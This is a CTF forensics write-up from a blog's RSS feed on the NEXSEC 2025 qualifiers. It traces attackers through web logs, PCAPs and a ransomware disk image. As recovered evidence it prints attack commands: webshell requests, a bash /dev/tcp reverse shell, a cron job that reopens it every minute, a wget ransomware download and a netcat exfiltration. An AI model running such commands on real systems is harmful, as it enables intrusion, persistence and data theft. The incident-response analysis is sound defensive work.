@@ -1,0 +1,750 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>FTK Imager on Rizzykun</title><link>https://rizzykun.github.io/tags/ftk-imager/</link><description>Recent content in FTK Imager on Rizzykun</description><generator>Hugo -- gohugo.io</generator><language>en-us</language><lastBuildDate>Tue, 16 Dec 2025 05:00:00 +0000</lastBuildDate><atom:link href="https://rizzykun.github.io/tags/ftk-imager/index.xml" rel="self" type="application/rss+xml"/><item><title>NEXSEC 2025: Qualifiers</title><link>https://rizzykun.github.io/p/nexsec-2025-qualifiers/</link><pubDate>Tue, 16 Dec 2025 05:00:00 +0000</pubDate><guid>https://rizzykun.github.io/p/nexsec-2025-qualifiers/</guid><description>&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-crontab.png" alt="Featured image of post NEXSEC 2025: Qualifiers" /&gt;&lt;p&gt;I played the NEXSEC 2025 qualifiers with team &lt;strong&gt;PERISAI Beta&lt;/strong&gt;, together with Jerit3787
+and Mynz. We went on to finish 3rd in the finals.&lt;/p&gt;
+&lt;p&gt;This page has the challenges I solved, under the names &lt;strong&gt;m0nt3r&lt;/strong&gt; and &lt;strong&gt;m0nst3r&lt;/strong&gt;. It is
+an edited version of my part of our
+&lt;a class="link" href="https://ctf.danplace.tech/posts/nexsec-2025-qualifiers/" target="_blank" rel="noopener"
+&gt;team writeup&lt;/a&gt;, which also covers
+the challenges my teammates solved.&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;Challenge&lt;/th&gt;
+&lt;th&gt;Type&lt;/th&gt;
+&lt;th&gt;Solved by&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#breadcrumbs" &gt;Breadcrumbs&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Web logs and PCAP&lt;/td&gt;
+&lt;td&gt;Me&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#classic" &gt;Classic&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Linux server triage&lt;/td&gt;
+&lt;td&gt;Me&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#oh-my-files" &gt;Oh My Files&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Ransomware disk image&lt;/td&gt;
+&lt;td&gt;Me and Mynz&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#security-incident" &gt;Security Incident&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Windows event logs&lt;/td&gt;
+&lt;td&gt;Me&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#rembayung" &gt;Rembayung&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Malicious Word document&lt;/td&gt;
+&lt;td&gt;Me&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#heres-the-dump-q1" &gt;Here&amp;rsquo;s the dump, Q1&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Deleted malware&lt;/td&gt;
+&lt;td&gt;Me&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;a class="link" href="#memoir-q9" &gt;MEMOIR, Q9&lt;/a&gt;&lt;/td&gt;
+&lt;td&gt;Memory image&lt;/td&gt;
+&lt;td&gt;Me (Q1 to Q8 are in the team writeup)&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;h2 id="breadcrumbs"&gt;&lt;a href="#breadcrumbs" class="header-anchor"&gt;&lt;/a&gt;Breadcrumbs
+&lt;/h2&gt;&lt;p&gt;A company received a job application that was really an attack. We had to follow the
+attacker through the web logs, then through a network capture.&lt;/p&gt;
+&lt;h3 id="part-1-the-web-log"&gt;&lt;a href="#part-1-the-web-log" class="header-anchor"&gt;&lt;/a&gt;Part 1: the web log
+&lt;/h3&gt;&lt;p&gt;&lt;strong&gt;Q1. What is the attacker&amp;rsquo;s IP address?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I searched &lt;code&gt;access.log&lt;/code&gt; with PowerShell&amp;rsquo;s &lt;code&gt;Select-String&lt;/code&gt; for signs of path traversal,
+SQL injection and command injection. One IP was running commands through a PHP file:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;span class="lnt"&gt;3
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;192.168.21.102 - - [13/Dec/2025:02:16:10 +0800] &amp;#34;GET /uploads/resume_aiman.pdf.php?cmd=whoami HTTP/1.1&amp;#34; 200 224
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;192.168.21.102 - - [13/Dec/2025:02:17:13 +0800] &amp;#34;GET /uploads/resume_aiman.pdf.php?cmd=id HTTP/1.1&amp;#34; 200 269
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;192.168.21.102 - - [13/Dec/2025:02:18:12 +0800] &amp;#34;GET /uploads/resume_aiman.pdf.php?cmd=uname%20-a HTTP/1.1&amp;#34; 200 386
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;nexsec25{192.168.21.102}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q2. What is the full name of the malicious file?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The same lines show it. The file uses a double extension, so it looks like a PDF resume
+but runs as PHP.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{resume_aiman.pdf.php}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q3. When was it uploaded?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I filtered the log to the attacker&amp;rsquo;s IP. Just before the first command, there is a POST to
+the application form:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;192.168.21.102 - - [13/Dec/2025:02:13:37 +0800] &amp;#34;POST /submit.php HTTP/1.1&amp;#34; 200 1218
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;nexsec25{13/Dec/2025:02:13:37 +0800}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q4. What was the first command?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;In time order, the first one is &lt;code&gt;whoami&lt;/code&gt; at 02:16:10.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{whoami}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q5. Which IP and port did the attacker plan to connect back to?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The attacker checked which tools were available, then sent this command (shown here after
+URL decoding):&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;bash -c &lt;span class="s1"&gt;&amp;#39;bash -i &amp;gt;&amp;amp; /dev/tcp/172.16.23.13/4444 0&amp;gt;&amp;amp;1&amp;#39;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;It is a reverse shell to 172.16.23.13 on port 4444.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{172.16.23.13:4444}&lt;/code&gt;&lt;/p&gt;
+&lt;h3 id="part-2-the-pcap"&gt;&lt;a href="#part-2-the-pcap" class="header-anchor"&gt;&lt;/a&gt;Part 2: the PCAP
+&lt;/h3&gt;&lt;p&gt;&lt;strong&gt;Q6. What was the first command in the reverse shell?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;In Wireshark, the TCP conversations showed many connections to port 4444. TCP stream 17
+was the first reverse shell session.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-first-shell.png"
+width="482"
+height="474"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-first-shell_hu_ded64fd1ecca8a74.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-first-shell.png 482w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="TCP stream 17: the first reverse shell session"
+class="gallery-image"
+data-flex-grow="101"
+data-flex-basis="244px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{cat /etc/os-release}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q7. Which user was the attacker running as?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The prompt in the same stream shows &lt;code&gt;www-data@server&lt;/code&gt;. That is the default Apache user on
+Ubuntu and Debian.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{www-data}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q8. Which directory did the shell start in?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The prompt shows this too. The shell started in the folder where the webshell was uploaded.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{/var/www/html/uploads}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q9. Which password hash file did the attacker fail to read?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-shadow.png"
+width="493"
+height="158"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-shadow_hu_cc11b1ba40ec4dd2.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-shadow.png 493w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The attacker is denied access to /etc/shadow"
+class="gallery-image"
+data-flex-grow="312"
+data-flex-basis="748px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{/etc/shadow}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q10. What command searched for SUID binaries?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-suid.png"
+width="482"
+height="420"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-suid_hu_27620e3b28d3bff6.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-suid.png 482w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The SUID search and its results"
+class="gallery-image"
+data-flex-grow="114"
+data-flex-basis="275px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;SUID binaries run with their owner&amp;rsquo;s rights, so attackers look for them to get root.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{find / -perm -4000 -type f 2&amp;gt;/dev/null}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q11. What command was used for persistence?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-crontab.png"
+width="602"
+height="180"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-crontab_hu_b15c1e8ccc878c1f.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-crontab.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The attacker adds a cron job"
+class="gallery-image"
+data-flex-grow="334"
+data-flex-basis="802px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;It adds a cron job that opens a new reverse shell every minute. This also explains why the
+capture had so many connections to port 4444.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{(crontab -l 2&amp;gt;/dev/null; echo &amp;quot;* * * * * /bin/bash -c 'bash -i &amp;gt;&amp;amp; /dev/tcp/172.16.23.13/4444 0&amp;gt;&amp;amp;1'&amp;quot;) | crontab -}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q12. What command listed the network connections in the second session?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The second session is TCP stream 23.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-ss.png"
+width="602"
+height="333"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-ss_hu_88b43029cc439d2c.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-ss.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The ss command in TCP stream 23"
+class="gallery-image"
+data-flex-grow="180"
+data-flex-basis="433px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{ss -tulpn}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q13. Whose home directory did the attacker try to open?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-sysadmin.png"
+width="567"
+height="166"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-sysadmin_hu_a179df106cbf1e80.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/breadcrumbs-sysadmin.png 567w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The attacker tries to read the sysadmin home folder and SSH key"
+class="gallery-image"
+data-flex-grow="341"
+data-flex-basis="819px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;The attacker also tried to read that user&amp;rsquo;s SSH key.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{sysadmin}&lt;/code&gt;&lt;/p&gt;
+&lt;h2 id="classic"&gt;&lt;a href="#classic" class="header-anchor"&gt;&lt;/a&gt;Classic
+&lt;/h2&gt;&lt;p&gt;We were given triage files from a compromised Linux server.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q1. Which service gave the attacker access?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I started with the failed logins in &lt;code&gt;last-btmp.txt&lt;/code&gt;. There were hundreds of failed SSH
+logins on different usernames.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-btmp.png"
+width="602"
+height="268"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-btmp_hu_2f574c0f4f559f0b.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-btmp.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Failed SSH logins, all from the same IP"
+class="gallery-image"
+data-flex-grow="224"
+data-flex-basis="539px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Then &lt;code&gt;last-wtmp.txt&lt;/code&gt; showed a successful login:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;centos pts/0 Sat Dec 13 09:17:17 2025 - Sat Dec 13 09:34:45 2025 (00:17) 100.96.0.2
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;nexsec25{SSH}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q2. Which IP did the attacker use?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The failed logins and the successful login both came from the same IP.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{100.96.0.2}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q3. What command downloaded the malicious file?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The user&amp;rsquo;s command history was inside an archive in the triage files:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;tar -xzOf hidden-user-home-dir.tar.gz home/centos/.bash_history
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-bash-history.png"
+width="361"
+height="256"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-bash-history.png 361w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The attacker’s commands in .bash_history"
+class="gallery-image"
+data-flex-grow="141"
+data-flex-basis="338px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;The attacker used &lt;code&gt;wget&lt;/code&gt; to download &lt;code&gt;init.sh&lt;/code&gt;, the ransomware script, then made it
+executable and ran it.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{wget --limit-rate=1k http://192.168.8.11:8080/init.sh}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q4. Which directory did the ransomware hit first?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The history shows the script running on &lt;code&gt;/home/centos/data_production/&lt;/code&gt;, and a
+&lt;code&gt;RANSOM_NOTE.txt&lt;/code&gt; in that folder right after. The &lt;code&gt;document&lt;/code&gt; folder came later.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{/home/centos/data_production/}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q5. Which tool sent files out?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-netcat.png"
+width="602"
+height="244"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-netcat_hu_81e4df7e68aa6282.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-netcat.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Two files are sent out with netcat"
+class="gallery-image"
+data-flex-grow="246"
+data-flex-basis="592px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{nc}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q6. Which file was sent first?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The first &lt;code&gt;nc&lt;/code&gt; command in the same history sends the maintenance notes. The second sends
+&lt;code&gt;Nexsec2025_System_Service_Config.conf&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{Nexsec2025_Operational_Maintenance_Notes.txt}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q7. What was the process ID of the transfer?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I searched the saved &lt;code&gt;ss -anepo&lt;/code&gt; output for netcat. One connection goes from the server to
+the attacker at 192.168.8.11:8888, with &lt;code&gt;pid=9169&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-ss-pid.png"
+width="602"
+height="260"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-ss-pid_hu_83be75d17e2814c1.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/classic-ss-pid.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The netcat connection with its process ID"
+class="gallery-image"
+data-flex-grow="231"
+data-flex-basis="555px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{9169}&lt;/code&gt;&lt;/p&gt;
+&lt;h2 id="oh-my-files"&gt;&lt;a href="#oh-my-files" class="header-anchor"&gt;&lt;/a&gt;Oh My Files
+&lt;/h2&gt;&lt;p&gt;&lt;em&gt;Solved with Mynz.&lt;/em&gt;&lt;/p&gt;
+&lt;p&gt;A user&amp;rsquo;s files were encrypted by ransomware, and we were given an image of their disk.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q1. What is the SHA256 of the disk image?&lt;/strong&gt;&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-powershell" data-lang="powershell"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="nb"&gt;Get-FileHash&lt;/span&gt; &lt;span class="n"&gt;-Path&lt;/span&gt; &lt;span class="p"&gt;.\&lt;/span&gt;&lt;span class="n"&gt;FAKHRIWORKSTATION_20251211&lt;/span&gt;&lt;span class="p"&gt;.&lt;/span&gt;&lt;span class="py"&gt;E01&lt;/span&gt; &lt;span class="n"&gt;-Algorithm&lt;/span&gt; &lt;span class="n"&gt;SHA256&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Flag: &lt;code&gt;nexsec25{C8F31718462337B4CC8218C2CA301CA9CA6122CCA71C708757F38788533CA076}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q2. What extension does the ransomware add?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I opened the image in FTK Imager and found the folder of the user, Fakhri.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-user-folder.png"
+width="228"
+height="547"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-user-folder.png 228w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Fakhri’s user folder in the disk image"
+class="gallery-image"
+data-flex-grow="41"
+data-flex-basis="100px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;The files in Documents end with &lt;code&gt;.lock&lt;/code&gt;. There is also a note named
+&lt;code&gt;!!! DECRYPT_YOUR_FILES !!!.txt&lt;/code&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-lock-extension.png"
+width="602"
+height="368"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-lock-extension_hu_d58ea21f97df7b7e.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-lock-extension.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Encrypted files and the ransom note in Documents"
+class="gallery-image"
+data-flex-grow="163"
+data-flex-basis="392px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{.lock}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q3. What is the SHA256 of the deleted archive?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;A deleted file is often still in the Recycle Bin, so I looked there for an archive. There
+was one large &lt;code&gt;.rar&lt;/code&gt; file.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-recycle-bin.png"
+width="602"
+height="144"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-recycle-bin_hu_81638ddd02833567.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-recycle-bin.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The deleted RAR file in the Recycle Bin"
+class="gallery-image"
+data-flex-grow="418"
+data-flex-basis="1003px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;I exported it, took its hash with &lt;code&gt;Get-FileHash&lt;/code&gt;, and searched for the hash on VirusTotal.
+It was flagged as malicious.&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{cfaa2ce425e2f472618323dcbceb2e3fc013100919a8dbf545bf15b4c45dae8f}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q4. Which CVE was used to deliver the ransomware?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;VirusTotal tags the file with the CVE, a path traversal bug in WinRAR.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-virustotal.png"
+width="602"
+height="271"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-virustotal_hu_a86bd226629822fe.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-virustotal.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="VirusTotal result for the RAR file, tagged cve-2025-8088"
+class="gallery-image"
+data-flex-grow="222"
+data-flex-basis="533px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{cve-2025-8088}&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Q5. Which MITRE ATT&amp;amp;CK technique matches the persistence?&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;I read an &lt;a class="link" href="https://www.anomali.com/blog/anomali-cyber-watch-winrar-malware-erlang-otp-exploitation-charon-ransomware" target="_blank" rel="noopener"
+&gt;article about this CVE&lt;/a&gt;
+that lists related techniques, then compared them on the MITRE ATT&amp;amp;CK website. The archive
+drops a file into the Windows Startup folder, so it runs when the user logs in. That is
+&lt;strong&gt;T1547.001: Registry Run Keys / Startup Folder&lt;/strong&gt;.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-mitre.png"
+width="602"
+height="169"
+srcset="https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-mitre_hu_f46261bddea50f53.png 480w, https://rizzykun.github.io/p/nexsec-2025-qualifiers/files-mitre.png 602w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="The MITRE ATT&amp;CK description of T1547.001"
+class="gallery-image"
+data-flex-grow="356"
+data-flex-basis="854px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;Flag: &lt;code&gt;nexsec25{T1547.001}&lt;/code&gt;&lt;/p&gt;
